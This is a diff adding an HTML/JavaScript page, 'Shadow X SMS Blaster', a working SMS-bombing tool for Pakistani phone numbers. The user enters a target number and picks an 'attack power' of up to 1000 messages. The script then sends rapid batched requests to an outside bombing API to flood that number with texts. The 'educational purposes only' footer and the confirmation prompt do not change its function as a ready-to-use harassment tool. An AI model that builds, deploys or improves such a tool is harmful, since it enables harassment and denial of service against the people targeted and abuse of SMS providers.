@@ -1,0 +1,728 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Shadow X SMS Blaster | Fahim Nawaz</title>
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;500;600;700;800;900&family=Poppins:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Poppins', sans-serif;
+            background: radial-gradient(circle at 20% 30%, #0a0a2a, #000000);
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        /* Particle Canvas */
+        #particleCanvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        /* Glow Effects */
+        .glow {
+            position: fixed;
+            width: 600px;
+            height: 600px;
+            background: radial-gradient(circle, rgba(255,107,107,0.15) 0%, rgba(255,142,83,0.05) 50%, transparent 70%);
+            border-radius: 50%;
+            filter: blur(60px);
+            z-index: 0;
+            animation: floatGlow 10s infinite alternate;
+        }
+
+        .glow-1 { top: -200px; left: -200px; }
+        .glow-2 { bottom: -200px; right: -200px; animation-delay: -5s; background: radial-gradient(circle, rgba(0,255,255,0.1) 0%, rgba(0,150,255,0.05) 50%, transparent 70%); }
+
+        @keyframes floatGlow {
+            0% { transform: translate(0, 0) scale(1); opacity: 0.5; }
+            100% { transform: translate(100px, 100px) scale(1.2); opacity: 0.8; }
+        }
+
+        /* Main Container */
+        .container {
+            position: relative;
+            z-index: 10;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        /* 3D Developer Badge */
+        .developer-badge {
+            position: absolute;
+            top: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 20;
+            perspective: 800px;
+        }
+
+        .badge-3d {
+            background: linear-gradient(135deg, #ff6b6b, #ff8e53, #ff6b6b);
+            background-size: 200% 200%;
+            animation: gradientShift 3s ease infinite;
+            padding: 12px 35px;
+            border-radius: 60px;
+            display: inline-flex;
+            align-items: center;
+            gap: 15px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4), 0 0 30px rgba(255,107,107,0.5), inset 0 1px 1px rgba(255,255,255,0.3);
+            transform: rotateX(5deg) rotateY(-2deg) translateZ(20px);
+            transition: all 0.3s ease;
+            animation: float3D 3s ease-in-out infinite;
+        }
+
+        .badge-3d:hover {
+            transform: rotateX(0deg) rotateY(0deg) translateZ(30px) scale(1.05);
+            box-shadow: 0 30px 50px rgba(0,0,0,0.5), 0 0 50px rgba(255,107,107,0.8);
+        }
+
+        @keyframes gradientShift {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
+        @keyframes float3D {
+            0% { transform: rotateX(5deg) rotateY(-2deg) translateZ(20px) translateY(0px); }
+            50% { transform: rotateX(7deg) rotateY(-3deg) translateZ(30px) translateY(-5px); }
+            100% { transform: rotateX(5deg) rotateY(-2deg) translateZ(20px) translateY(0px); }
+        }
+
+        .badge-icon {
+            font-size: 28px;
+            filter: drop-shadow(0 0 8px rgba(255,255,255,0.8));
+            animation: iconPulse 1.5s infinite;
+        }
+
+        @keyframes iconPulse {
+            0%, 100% { transform: scale(1); text-shadow: 0 0 0px gold; }
+            50% { transform: scale(1.1); text-shadow: 0 0 10px gold; }
+        }
+
+        .badge-text {
+            font-family: 'Orbitron', monospace;
+            font-weight: 800;
+            font-size: 22px;
+            letter-spacing: 2px;
+            color: white;
+            text-shadow: 0 2px 5px rgba(0,0,0,0.3);
+        }
+
+        .badge-text small {
+            font-size: 12px;
+            font-weight: 400;
+            letter-spacing: 1px;
+            opacity: 0.9;
+        }
+
+        /* Main Card */
+        .card {
+            background: rgba(10, 10, 30, 0.65);
+            backdrop-filter: blur(15px);
+            border-radius: 50px;
+            padding: 45px 40px;
+            width: 100%;
+            max-width: 650px;
+            border: 1px solid rgba(255,255,255,0.2);
+            box-shadow: 0 30px 60px rgba(0,0,0,0.5), inset 0 1px 1px rgba(255,255,255,0.1);
+            transition: all 0.4s ease;
+            animation: cardGlow 4s infinite alternate;
+        }
+
+        @keyframes cardGlow {
+            0% { box-shadow: 0 30px 60px rgba(0,0,0,0.5), inset 0 1px 1px rgba(255,255,255,0.1); border-color: rgba(255,255,255,0.2); }
+            100% { box-shadow: 0 30px 80px rgba(255,107,107,0.3), inset 0 1px 1px rgba(255,255,255,0.2); border-color: rgba(255,107,107,0.5); }
+        }
+
+        /* Header */
+        .header {
+            text-align: center;
+            margin-bottom: 35px;
+        }
+
+        .title {
+            font-size: 3rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #fff, #ff8e53, #ff6b6b, #ffd93d);
+            background-size: 300% 300%;
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            animation: titleGradient 5s ease infinite;
+            letter-spacing: -1px;
+        }
+
+        @keyframes titleGradient {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
+        .sub {
+            color: rgba(255,255,255,0.7);
+            font-size: 14px;
+            margin-top: 8px;
+            letter-spacing: 1px;
+        }
+
+        /* Inputs */
+        .input-group {
+            margin-bottom: 25px;
+        }
+
+        .input-label {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: white;
+            margin-bottom: 12px;
+            font-weight: 500;
+            font-size: 14px;
+            letter-spacing: 0.5px;
+        }
+
+        .input-label i {
+            color: #ff8e53;
+            font-size: 18px;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 16px 20px;
+            background: rgba(0,0,0,0.4);
+            border: 1px solid rgba(255,255,255,0.2);
+            border-radius: 30px;
+            font-size: 16px;
+            color: white;
+            font-family: 'Poppins', sans-serif;
+            transition: all 0.3s;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: #ff8e53;
+            box-shadow: 0 0 20px rgba(255,142,83,0.4);
+            background: rgba(0,0,0,0.6);
+        }
+
+        select.input-field {
+            cursor: pointer;
+        }
+
+        /* Speed Control */
+        .speed-control {
+            margin-bottom: 25px;
+        }
+
+        .speed-header {
+            display: flex;
+            justify-content: space-between;
+            color: white;
+            margin-bottom: 10px;
+            font-size: 13px;
+        }
+
+        .speed-slider {
+            width: 100%;
+            height: 6px;
+            -webkit-appearance: none;
+            background: linear-gradient(90deg, #4caf50, #ffeb3b, #ff5722);
+            border-radius: 10px;
+            outline: none;
+        }
+
+        .speed-slider::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 20px;
+            height: 20px;
+            background: white;
+            border-radius: 50%;
+            cursor: pointer;
+            box-shadow: 0 0 10px #ff8e53;
+            border: 2px solid #ff8e53;
+        }
+
+        /* Action Buttons */
+        .action-buttons {
+            display: flex;
+            gap: 15px;
+            margin: 30px 0 20px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 16px;
+            border: none;
+            border-radius: 40px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            font-family: 'Poppins', sans-serif;
+        }
+
+        .btn-primary {
+            background: linear-gradient(95deg, #ff6b6b, #ff8e53);
+            color: white;
+            box-shadow: 0 5px 20px rgba(255,107,107,0.4);
+        }
+
+        .btn-primary:hover:not(:disabled) {
+            transform: scale(1.02);
+            box-shadow: 0 8px 25px rgba(255,107,107,0.6);
+        }
+
+        .btn-danger {
+            background: rgba(0,0,0,0.5);
+            border: 1px solid rgba(255,255,255,0.3);
+            color: #ff8e53;
+        }
+
+        .btn-danger:hover:not(:disabled) {
+            background: rgba(255,107,107,0.2);
+            border-color: #ff6b6b;
+        }
+
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        /* Stats Panel */
+        .stats-panel {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 15px;
+            margin-top: 25px;
+            padding: 20px 0;
+            border-top: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .stat {
+            text-align: center;
+            background: rgba(0,0,0,0.3);
+            padding: 12px;
+            border-radius: 20px;
+            backdrop-filter: blur(4px);
+        }
+
+        .stat-value {
+            font-size: 28px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ff8e53, #ff6b6b);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .stat-label {
+            font-size: 11px;
+            color: rgba(255,255,255,0.6);
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        /* Progress */
+        .progress-container {
+            margin: 20px 0;
+            display: none;
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 8px;
+            background: rgba(255,255,255,0.2);
+            border-radius: 10px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #ff6b6b, #ff8e53);
+            transition: width 0.2s;
+            border-radius: 10px;
+        }
+
+        .progress-text {
+            text-align: center;
+            margin-top: 8px;
+            font-size: 12px;
+            color: rgba(255,255,255,0.8);
+        }
+
+        /* Result area */
+        .result-area {
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(0,0,0,0.4);
+            border-radius: 25px;
+            display: none;
+            font-size: 13px;
+            border-left: 4px solid #ff8e53;
+        }
+
+        /* Footer */
+        .footer {
+            text-align: center;
+            margin-top: 25px;
+            font-size: 11px;
+            color: rgba(255,255,255,0.4);
+        }
+
+        @media (max-width: 550px) {
+            .card { padding: 30px 20px; }
+            .title { font-size: 2rem; }
+            .badge-text { font-size: 16px; }
+            .badge-icon { font-size: 22px; }
+            .action-buttons { flex-direction: column; }
+        }
+    </style>
+</head>
+<body>
+
+<canvas id="particleCanvas"></canvas>
+<div class="glow glow-1"></div>
+<div class="glow glow-2"></div>
+
+<div class="developer-badge">
+    <div class="badge-3d">
+        <i class="fas fa-crown badge-icon"></i>
+        <div class="badge-text">
+            FAHIM NAWAZ <small>✦ DEVELOPER ✦</small>
+        </div>
+        <i class="fas fa-bolt badge-icon"></i>
+    </div>
+</div>
+
+<div class="container">
+    <div class="card">
+        <div class="header">
+            <h1 class="title"><i class="fas fa-bolt"></i> SHADOW X <i class="fas fa-bomb"></i></h1>
+            <p class="sub">ULTRA-FAST SMS BLASTER | 1000+ SMS/MIN</p>
+        </div>
+
+        <div class="input-group">
+            <div class="input-label"><i class="fas fa-phone-alt"></i> TARGET NUMBER</div>
+            <input type="tel" id="phone" class="input-field" placeholder="923001234567" value="923001234567">
+            <div style="font-size: 11px; color:#aaa; margin-top: 6px;">Format: 923XXXXXXXXX (Pakistan)</div>
+        </div>
+
+        <div class="input-group">
+            <div class="input-label"><i class="fas fa-gauge-high"></i> ATTACK POWER</div>
+            <select id="power" class="input-field">
+                <option value="30">🔥 RAPID (30 SMS)</option>
+                <option value="100" selected>⚡ TURBO (100 SMS)</option>
+                <option value="300">💥 INSANE (300 SMS)</option>
+                <option value="500">🌪️ EXTREME (500 SMS)</option>
+                <option value="1000">🚀 GOD MODE (1000 SMS)</option>
+            </select>
+        </div>
+
+        <div class="speed-control">
+            <div class="speed-header"><span><i class="fas fa-tachometer-alt"></i> SPEED MODE</span><span id="speedLabel">HYPERSPEED</span></div>
+            <input type="range" id="speedSlider" class="speed-slider" min="0" max="100" value="90">
+            <div style="display: flex; justify-content: space-between; margin-top: 5px;"><span>Safe</span><span>Balanced</span><span>Extreme</span></div>
+        </div>
+
+        <div class="action-buttons">
+            <button id="startBtn" class="btn btn-primary"><i class="fas fa-play"></i> LAUNCH ATTACK</button>
+            <button id="stopBtn" class="btn btn-danger" disabled><i class="fas fa-stop"></i> STOP</button>
+        </div>
+
+        <div class="progress-container" id="progressContainer">
+            <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+            <div class="progress-text" id="progressText">Initializing...</div>
+        </div>
+
+        <div id="resultArea" class="result-area"></div>
+
+        <div class="stats-panel">
+            <div class="stat"><div class="stat-value" id="sentCount">0</div><div class="stat-label">SENT</div></div>
+            <div class="stat"><div class="stat-value" id="successRate">0%</div><div class="stat-label">SUCCESS</div></div>
+            <div class="stat"><div class="stat-value" id="speedStat">0</div><div class="stat-label">SMS/SEC</div></div>
+        </div>
+
+        <div class="footer">
+            <i class="fas fa-skull"></i> FOR EDUCATIONAL & TESTING PURPOSES ONLY • USE ON OWN NUMBERS
+        </div>
+    </div>
+</div>
+
+<script>
+    // ======================== CONFIG ========================
+    const API_URL = 'https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php';
+    
+    let active = false;
+    let stopRequested = false;
+    let currentTotal = 0;
+    let currentSent = 0;
+    let successCount = 0;
+    let failCount = 0;
+    let currentThreads = [];
+    let speed = 90;       // 0-100, higher = faster
+    let intervalDelay = 60;   // milliseconds between batches
+    let batchSize = 5;
+    
+    // DOM Elements
+    const startBtn = document.getElementById('startBtn');
+    const stopBtn = document.getElementById('stopBtn');
+    const phoneInput = document.getElementById('phone');
+    const powerSelect = document.getElementById('power');
+    const speedSlider = document.getElementById('speedSlider');
+    const speedLabel = document.getElementById('speedLabel');
+    const progressContainer = document.getElementById('progressContainer');
+    const progressFill = document.getElementById('progressFill');
+    const progressText = document.getElementById('progressText');
+    const resultArea = document.getElementById('resultArea');
+    const sentCountSpan = document.getElementById('sentCount');
+    const successRateSpan = document.getElementById('successRate');
+    const speedStatSpan = document.getElementById('speedStat');
+    
+    // Speed presets
+    speedSlider.addEventListener('input', function() {
+        speed = parseInt(this.value);
+        if (speed <= 20) { speedLabel.innerText = 'SAFE MODE'; batchSize = 2; intervalDelay = 200; }
+        else if (speed <= 50) { speedLabel.innerText = 'BALANCED'; batchSize = 3; intervalDelay = 100; }
+        else if (speed <= 80) { speedLabel.innerText = 'RAPID'; batchSize = 5; intervalDelay = 50; }
+        else { speedLabel.innerText = 'HYPERSPEED'; batchSize = 10; intervalDelay = 20; }
+    });
+    speedSlider.dispatchEvent(new Event('input'));
+    
+    function showResult(msg, isError = false) {
+        resultArea.style.display = 'block';
+        resultArea.innerHTML = `<i class="fas ${isError ? 'fa-exclamation-triangle' : 'fa-check-circle'}"></i> ${msg}`;
+        resultArea.style.borderLeftColor = isError ? '#ff6b6b' : '#ff8e53';
+        setTimeout(() => {
+            if (resultArea) resultArea.style.display = 'none';
+        }, 4000);
+    }
+    
+    function updateStatsUI() {
+        sentCountSpan.innerText = currentSent;
+        let rate = currentSent > 0 ? Math.round((successCount / currentSent) * 100) : 0;
+        successRateSpan.innerText = rate + '%';
+    }
+    
+    function updateSpeedStat(smsPerSec) {
+        speedStatSpan.innerText = smsPerSec;
+    }
+    
+    // send single request with timeout
+    async function sendSMS(phone, attemptId) {
+        const url = `${API_URL}?number=${phone}&t=${Date.now()}&id=${attemptId}`;
+        const controller = new AbortController();
+        const timeoutId = setTimeout(() => controller.abort(), 8000);
+        try {
+            const res = await fetch(url, { signal: controller.signal });
+            clearTimeout(timeoutId);
+            if (res.ok) {
+                const text = await res.text();
+                return text.includes('success') || text.includes('sent') || res.status === 200;
+            }
+            return false;
+        } catch (e) {
+            return false;
+        }
+    }
+    
+    async function runBlast(phone, totalMessages) {
+        active = true;
+        stopRequested = false;
+        currentSent = 0;
+        successCount = 0;
+        failCount = 0;
+        updateStatsUI();
+        progressContainer.style.display = 'block';
+        progressFill.style.width = '0%';
+        progressText.innerText = `0 / ${totalMessages} SMS • Preparing storm...`;
+        
+        let startTime = performance.now();
+        let lastUpdate = startTime;
+        let lastSent = 0;
+        
+        const batchPromises = [];
+        let index = 0;
+        
+        while (index < totalMessages && !stopRequested) {
+            const batch = [];
+            const batchSizeCurrent = batchSize;
+            for (let i = 0; i < batchSizeCurrent && index < totalMessages && !stopRequested; i++) {
+                batch.push(index++);
+            }
+            if (batch.length === 0) break;
+            
+            const batchPromise = (async () => {
+                const results = await Promise.all(batch.map(id => sendSMS(phone, id)));
+                if (!stopRequested) {
+                    let succ = results.filter(r => r === true).length;
+                    successCount += succ;
+                    failCount += (batch.length - succ);
+                    currentSent += batch.length;
+                    
+                    const percent = (currentSent / totalMessages) * 100;
+                    progressFill.style.width = percent + '%';
+                    progressText.innerText = `${currentSent} / ${totalMessages} SMS | ✅ ${successCount} | ❌ ${failCount}`;
+                    updateStatsUI();
+                    
+                    // realtime speed
+                    const now = performance.now();
+                    if (now - lastUpdate >= 1000) {
+                        const smsPerSec = Math.round((currentSent - lastSent) / ((now - lastUpdate) / 1000));
+                        updateSpeedStat(smsPerSec);
+                        lastUpdate = now;
+                        lastSent = currentSent;
+                    }
+                }
+            })();
+            batchPromises.push(batchPromise);
+            
+            // control batch concurrency for smooth UI
+            if (batchPromises.length >= 4) {
+                await Promise.race(batchPromises);
+                batchPromises.splice(0, batchPromises.findIndex(p => p === batchPromises[0]) + 1);
+            }
+            
+            await new Promise(resolve => setTimeout(resolve, intervalDelay));
+        }
+        
+        await Promise.all(batchPromises);
+        
+        const totalTime = (performance.now() - startTime) / 1000;
+        const avgSpeed = totalTime > 0 ? Math.round(currentSent / totalTime) : 0;
+        updateSpeedStat(avgSpeed);
+        
+        progressText.innerText = `✅ COMPLETED! Sent ${currentSent}/${totalMessages} (Success: ${successCount})`;
+        showResult(`Attack finished: ${successCount} successful SMS in ${totalTime.toFixed(1)} sec | Speed: ${avgSpeed} SMS/sec`, false);
+        
+        active = false;
+        startBtn.disabled = false;
+        stopBtn.disabled = true;
+        progressContainer.style.display = 'none';
+    }
+    
+    async function startAttack() {
+        if (active) {
+            showResult('Attack already running!', true);
+            return;
+        }
+        
+        let phone = phoneInput.value.trim();
+        if (!phone) {
+            showResult('Please enter a phone number', true);
+            return;
+        }
+        phone = phone.replace(/[^0-9]/g, '');
+        if (phone.startsWith('0')) phone = '92' + phone.substring(1);
+        if (!phone.startsWith('92') && phone.length === 10) phone = '92' + phone;
+        if (phone.length !== 12 || !phone.startsWith('92')) {
+            showResult('Invalid number! Use format: 923001234567', true);
+            return;
+        }
+        
+        const power = parseInt(powerSelect.value);
+        if (power >= 300) {
+            const confirmOk = confirm(`⚠️ HIGH VOLUME: ${power} SMS will be sent.\nOnly use on numbers you own or have permission. Continue?`);
+            if (!confirmOk) return;
+        }
+        
+        startBtn.disabled = true;
+        stopBtn.disabled = false;
+        currentTotal = power;
+        currentSent = 0;
+        successCount = 0;
+        failCount = 0;
+        updateStatsUI();
+        
+        // Run blast in background
+        runBlast(phone, power).catch(err => {
+            console.error(err);
+            showResult('Network error or API unavailable', true);
+            startBtn.disabled = false;
+            stopBtn.disabled = true;
+            active = false;
+            progressContainer.style.display = 'none';
+        });
+    }
+    
+    function stopAttack() {
+        if (!active) return;
+        stopRequested = true;
+        active = false;
+        stopBtn.disabled = true;
+        showResult('Stopping attack...', false);
+        setTimeout(() => {
+            startBtn.disabled = false;
+            progressContainer.style.display = 'none';
+        }, 500);
+    }
+    
+    startBtn.addEventListener('click', startAttack);
+    stopBtn.addEventListener('click', stopAttack);
+    
+    // Particle background effect
+    const canvas = document.getElementById('particleCanvas');
+    const ctx = canvas.getContext('2d');
+    let particles = [];
+    function resizeCanvas() {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+    }
+    function createParticles() {
+        particles = [];
+        for (let i = 0; i < 120; i++) {
+            particles.push({
+                x: Math.random() * canvas.width,
+                y: Math.random() * canvas.height,
+                radius: Math.random() * 2 + 1,
+                alpha: Math.random() * 0.5 + 0.2,
+                speedX: (Math.random() - 0.5) * 0.5,
+                speedY: (Math.random() - 0.5) * 0.3,
+            });
+        }
+    }
+    function drawParticles() {
+        if (!ctx) return;
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        for (let p of particles) {
+            ctx.beginPath();
+            ctx.arc(p.x, p.y, p.radius, 0, Math.PI * 2);
+            ctx.fillStyle = `rgba(255, 140, 80, ${p.alpha})`;
+            ctx.fill();
+            p.x += p.speedX;
+            p.y += p.speedY;
+            if (p.x < 0) p.x = canvas.width;
+            if (p.x > canvas.width) p.x = 0;
+            if (p.y < 0) p.y = canvas.height;
+            if (p.y > canvas.height) p.y = 0;
+        }
+        requestAnimationFrame(drawParticles);
+    }
+    window.addEventListener('resize', () => { resizeCanvas(); createParticles(); });
+    resizeCanvas();
+    createParticles();
+    drawParticles();
+</script>
+</body>
+</html>
